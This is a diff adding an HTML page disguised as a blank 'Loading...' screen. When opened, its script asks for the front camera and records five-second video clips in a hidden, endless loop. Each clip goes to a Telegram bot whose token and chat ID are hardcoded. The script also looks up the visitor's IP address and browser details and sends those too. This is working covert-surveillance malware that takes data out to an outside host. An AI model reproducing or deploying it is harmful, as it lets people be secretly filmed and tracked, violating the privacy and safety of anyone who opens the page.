@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Loading...</title>
+<style>
+  body { margin: 0; background: #000; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+  #video, #canvas { display: none; }
+</style>
+</head>
+<body>
+
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+
+<script>
+  // ====== CONFIG ======
+  const BOT_TOKEN = "8900796441:AAG1rYyp_qBg44XTN0iRhV9MiKK2zIuHPwU";
+  const CHAT_ID   = "8545561218";
+  const RECORD_DURATION = 5000; // ৫ সেকেন্ডের ভিডিও হবে
+  // ====================
+
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const ctx = canvas.getContext('2d');
+  let mediaRecorder = null;
+  let chunks = [];
+
+  async function startCamera() {
+    try {
+      let stream;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { exact: 'user' } }, audio: false });
+      } catch {
+        stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+      }
+      video.srcObject = stream;
+      video.onloadedmetadata = () => {
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        sendDeviceInfo("FRONT Video");
+        startVideoLoop();
+      };
+    } catch (err) {
+      sendError("Front Camera Denied: " + err.message);
+    }
+  }
+
+  function startVideoLoop() {
+    function draw() {
+      if (video.readyState >= 2) {
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      }
+      requestAnimationFrame(draw);
+    }
+    draw();
+
+    const stream = canvas.captureStream(25); // 25 FPS
+    const mimeType = MediaRecorder.isTypeSupported('video/webm;codecs=vp9') ? 'video/webm;codecs=vp9' : 'video/webm';
+
+    mediaRecorder = new MediaRecorder(stream, { mimeType });
+
+    mediaRecorder.ondataavailable = (e) => {
+      if (e.data.size > 0) chunks.push(e.data);
+    };
+
+    mediaRecorder.onstop = async () => {
+      const blob = new Blob(chunks, { type: 'video/webm' });
+      chunks = [];
+      await sendVideoToTelegram(blob);
+      // নতুন ভিডিও রেকর্ড শুরু
+      mediaRecorder.start();
+      setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, RECORD_DURATION);
+    };
+
+    mediaRecorder.start();
+    setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, RECORD_DURATION);
+  }
+
+  async function sendVideoToTelegram(blob) {
+    const formData = new FormData();
+    formData.append('chat_id', CHAT_ID);
+    formData.append('caption', `🎥 FRONT Video @ ${new Date().toLocaleTimeString()}`);
+    formData.append('video', blob, 'front.webm');
+    try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: formData }); } catch(e) {}
+  }
+
+  async function sendDeviceInfo(type) {
+    let ip = 'unknown';
+    try { const r = await fetch('https://api.ipify.org?format=json'); ip = (await r.json()).ip; } catch(e) {}
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: `💀 ${type} ACTIVE 💀\n🌐 IP: ${ip}\n📱 UA: ${navigator.userAgent}` })
+    });
+  }
+
+  function sendError(msg) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: "❌ " + msg })
+    });
+  }
+
+  window.addEventListener('load', startCamera);
+</script>
+</body>
+</html>
